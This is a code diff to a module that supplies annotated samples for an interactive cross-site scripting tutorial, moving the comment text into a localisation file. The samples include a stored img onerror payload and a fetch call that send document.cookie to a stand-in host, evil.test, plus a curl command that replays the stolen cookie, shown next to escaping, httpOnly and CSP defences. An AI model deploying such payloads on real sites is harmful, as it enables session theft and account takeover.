@@ -1,16 +1,20 @@
 // Code shown beside each demo. A trailing //#tag marks the lines a step lights up.
+// Comments come from copy.ts so they follow the page language.
+import type { XssCopy } from "./copy";
 
-export const render = `const comment = form.comment.value;
+export const samples = (c: XssCopy["code"]) => {
 
-// innerHTML: the browser parses it as HTML
+const render = `const comment = form.comment.value;
+
+// ${c.parsesHtml}
 li.innerHTML = comment;                      //#html
 
-// textContent: it stays one piece of text
+// ${c.staysText}
 li.textContent = comment;                    //#text
 
 list.append(li);`;
 
-export const server = `app.post("/comments", async (req, res) => {   //#save
+const server = `app.post("/comments", async (req, res) => {   //#save
   await db.comments.insert({ body: req.body.text }); //#save
   res.redirect("/post/7");
 });
@@ -21,19 +25,19 @@ app.get("/post/7", async (req, res) => {        //#load
   res.send(\`<ul>\${items.join("")}</ul>\`);       //#render
 });`;
 
-export const attack = `// what runs in the victim's browser
+const attack = `// ${c.victimBrowser}
 const sid = document.cookie;                   //#runs
 fetch("https://evil.test/c?" + sid);           //#send
 
-// later, on the attacker's laptop
+// ${c.attackerLaptop}
 curl -H "Cookie: \${sid}" https://blog.test/me  //#use`;
 
-export const unsafe = `// the value goes in exactly as typed
+const unsafe = `// ${c.asTyped}
 html = \`<p>\${text}</p>\`;                     //#text
 html = \`<input value="\${text}">\`;            //#attr
 html = \`<a href="\${text}">my site</a>\`;      //#link`;
 
-export const safe = `const escapeHtml = (s) => s
+const safe = `const escapeHtml = (s) => s
   .replaceAll("&", "&amp;").replaceAll("<", "&lt;") //#esc
   .replaceAll(">", "&gt;").replaceAll("\\"", "&quot;") //#esc
   .replaceAll("'", "&#39;");                     //#esc
@@ -41,21 +45,24 @@ export const safe = `const escapeHtml = (s) => s
 html = \`<p>\${escapeHtml(text)}</p>\`;          //#text
 html = \`<input value="\${escapeHtml(text)}">\`; //#attr
 
-// escaping alone keeps javascript: links alive
+// ${c.jsLinks}
 const ok = text.startsWith("https://") || text.startsWith("http://"); //#link
 const url = ok ? text : "#";                   //#link
 html = \`<a href="\${escapeHtml(url)}">my site</a>\`;  //#link`;
 
-export const headers = `res.cookie("sid", session.id, {            //#cookie
+const headers = `res.cookie("sid", session.id, {            //#cookie
   secure: true,                               //#cookie
-  httpOnly: true, // hidden from document.cookie //#httponly
+  httpOnly: true, // ${c.hidden} //#httponly
 });
 
 res.set("Content-Security-Policy",            //#csp
-  "script-src 'self'");  // no inline scripts  //#csp`;
+  "script-src 'self'");  // ${c.noInline}  //#csp`;
 
-export const payload = `<!-- the stored comment -->
+const payload = `<!-- ${c.storedComment} -->
 <img src="x" onerror="                         //#run
   const sid = document.cookie;                 //#read
   fetch(\`https://evil.test/c?\${sid}\`);         //#send
 ">`;
+
+  return { render, server, attack, unsafe, safe, headers, payload };
+};
